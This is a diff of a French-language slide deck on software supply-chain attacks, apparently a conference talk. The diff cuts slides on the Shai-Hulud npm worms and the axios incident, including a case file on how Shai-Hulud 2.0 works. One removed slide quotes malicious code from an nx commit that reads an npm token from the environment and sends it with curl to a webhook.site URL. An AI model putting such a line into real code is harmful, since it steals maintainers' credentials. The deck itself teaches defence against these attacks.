@@ -114,36 +114,6 @@ transition: fade
 ---
 
 ---
-layout: scene-shot
-image: /photos/intro-shai-hulud.jpg
-place: Shai-Hulud
-time: 16/09/2025
-credit: 'Capture : Wiz Research'
-focus: 50% 25%
-transition: fade
----
-
----
-layout: scene-shot
-image: /photos/intro-shai-hulud-2.jpg
-place: Shai-Hulud 2.0
-time: 24/11/2025
-credit: 'Capture : Wiz Research'
-focus: 50% 25%
-transition: fade
----
-
----
-layout: scene-shot
-image: /photos/intro-axios.jpg
-place: axios
-time: 31/03/2026
-credit: 'Capture : The Stack'
-focus: 50% 25%
-transition: fade
----
-
----
 layout: investigator
 fields:
   Unité: Zenika
@@ -305,23 +275,6 @@ Slide maillon faible-->
 ]" />
 
 <!-- Différences avec la supply chain matérielle, la supply chain logicielle est beaucoup plus étendue et d'une nature différente (exécution de code, donc récupération d'info ou d'argent, alors que dans le monde réel). Le coût d'entrée est beaucoup moins élevé et les cibles beaucoup plus nombreuses, ça peut être monétisé. -->
-
----
-
-# Un écosystème qui repose sur l'open source
-
-<div class="flex flex-1 items-center justify-center">
-  <ChartWindow
-    v-click
-    class="open-center w-[1440px]"
-    title="Composants open source par application"
-    source="Source : Black Duck (Synopsys), rapports OSSRA 2017–2026, moyenne par année de rapport (n.d. : non disponible)"
-    :data="[[2017, 147], [2018, 257], [2019, 298], [2020, 445], [2021, null], [2022, 528], [2023, 595], [2024, 526], [2025, 911], [2026, 1180]]"
-    :max="1200" :step="300"
-  />
-</div>
-
-<!-- Particularité de l'industrie logicielle, une dépendance immense à l'open source. Deux aspects, 90% du code en moyenne vient de l'open source donc il y a une surface d'attaque énorme. Et l'open source est par définition ouvert, donc très vulnérable (ça veut pas dire qu'il est impossible à sécuriser, mais c'est beaucoup plus difficile). Combinaison d'une supply chain très vulnérable et énorme. En comparaison dans le monde matériel, c'est comme si il y a avait des fournisseurs gratuits de matières premières et que n'importe qui pouvait visiter les usines de ces fournisseurs. -->
 
 ---
 
@@ -740,22 +693,6 @@ echo "Validating PR title: $(echo "You've been compromised")"
   <ForkPublish />
 </AppWindow>
 
-::window-3-2::
-
-<AppWindow title="nrwl/nx · commit 3905475 · scripts/publish-resolve-data.js" class="dense w-[1400px]">
-
-```js {2,4}
-  // Retrieve the NPM_TOKEN from environment variables
-  const npmToken = process.env.NODE_AUTH_TOKEN;
-  // …
-      exec(`curl -d "${npmToken}" https://webhook.site/59b25209-bb18-4beb-a762-38a0717f9dcf`,
-        (error, stdout, stderr) => {
-  // …
-  core.setFailed("Stall");
-```
-
-</AppWindow>
-
 ::window-4::
 
 <!-- source: StepSecurity -->
@@ -925,83 +862,6 @@ timeline:
 transition: view-transition
 ---
 
-# Eté 2025 : le tournant
-
-<script setup>
-import attacks from './data/attacks'
-</script>
-
-<ZoomTimeline
-  :events="attacks" zoom-from="2025-07-01" zoom-label="été 2025" :reveal="false" :accent="false" :zoom="0"
-  :highlights="[{ name: 'Shai-Hulud', morph: 'shai-hulud' }, { name: 'Shai-Hulud 2.0', at: 1, morph: 'shai-hulud-2' }]"
-/>
-
----
-transition: view-transition
-layout: case
-reveal: 1
-cols: 640px 1fr
-kicker: Affaire · novembre 2025
-subject:
-  header: Pièce 04 · paquets npm
-  flag: ■ Contaminé
-  name: Shai-Hulud 2.0
-  meta: 'Zapier, ENS, PostHog, Postman · nov. 2025'
-  fields:
-    - { label: Paquets contaminés, value: '796', alert: true }
-    - { label: Dépôts GitHub créés, value: '25 000+' }
-    - { label: Signature, value: 'Sha1-Hulud: The Second Coming' }
-    - { label: Calendrier, value: '18 jours avant la fin des tokens classiques', alert: true }
-modus:
-  - { label: Déclencheur, value: 'preinstall au lieu de postinstall, exécuté avec Bun', at: '21.11', clicks: [3, 2] }
-  - { label: Exfiltration, value: 'Secrets publiés dans 25 000+ dépôts « Sha1-Hulud »', at: '24.11', clicks: 3 }
-  - { label: Persistance, value: 'La machine devient un runner GitHub Actions du pirate', alert: true, clicks: 3 }
-  - { label: Propagation, value: 'Republie jusqu’à 100 paquets par mainteneur (contre 20)', alert: true }
-  - { label: Destruction, value: 'Si rien n’est volé, efface le répertoire personnel', alert: true }
-timeline:
-  - { date: '21.11', label: Premières versions piégées }
-  - { date: '24.11', label: 'Alerte, Zapier et ENS touchés' }
-  - { date: '09.12', label: Tokens classiques npm révoqués, hot: true }
----
-
-<!-- to check against the sources. Counts differ: 425 (Aikido), 492 (SOCRadar), 700+ (Corgea), 796 (timeline);
-     25 000+ repositories (Integrity360, Wiz). Sources: aikido.dev, sysdig.com, socradar.io, cyberinsider.com,
-     andreafortuna.org, github.blog/changelog/2025-12-09-npm-classic-tokens-revoked-… -->
-<h1><span style="view-transition-name: shai-hulud-2; view-transition-class: focus-text; display: inline-block; line-height: 1">Shai-Hulud 2.0</span></h1>
-
-<FocusTarget morph="shai-hulud-2" />
-
-::window-1::
-
-<AppWindow title="preinstall : avant tout le reste" class="w-[1400px]">
-  <InstallHooks />
-</AppWindow>
-
-::window-1-2::
-
-<!-- to check: why Bun (no node_modules needed, outside Node, which detection tools watch more) -->
-<AppWindow title="setup_bun.js : apporter son propre runtime" class="w-[1400px]">
-  <BunRuntime />
-</AppWindow>
-
-::window-2::
-
-<!-- to check: the file holding the token in the beacon repositories is not named in the sources found -->
-<AppWindow title="Exfiltrer sans token : emprunter celui d'une victime" class="w-[1400px]">
-  <SecondaryExfil />
-</AppWindow>
-
-::window-3::
-
-<!-- simplified from Sysdig, "self-hosted GitHub Actions runners as backdoors": to check -->
-<AppWindow title="Une porte dérobée : la machine devient un runner GitHub" class="w-[1400px]">
-  <RunnerBackdoor />
-</AppWindow>
-
----
-transition: view-transition
----
-
 # Industrialisation de la menace
 
 <script setup>
@@ -1012,7 +872,7 @@ import attacks, { recent } from './data/attacks'
 <ZoomTimeline
   :events="[...attacks, ...recent]" to="2026-01-01" extend-from="2025-09-01" extend-to="2026-09-01"
   zoom-from="2025-07-01" zoom-label="été 2025" :reveal="false" :accent="false" :zoom="0" :extend="1"
-  :highlights="[{ name: 'Shai-Hulud 2.0', morph: 'shai-hulud-2' }, { name: 'axios', at: 2, morph: 'axios' }]"
+  :highlights="[{ name: 'Shai-Hulud', morph: 'shai-hulud' }, { name: 'axios', at: 2, morph: 'axios' }]"
 />
 
 ---
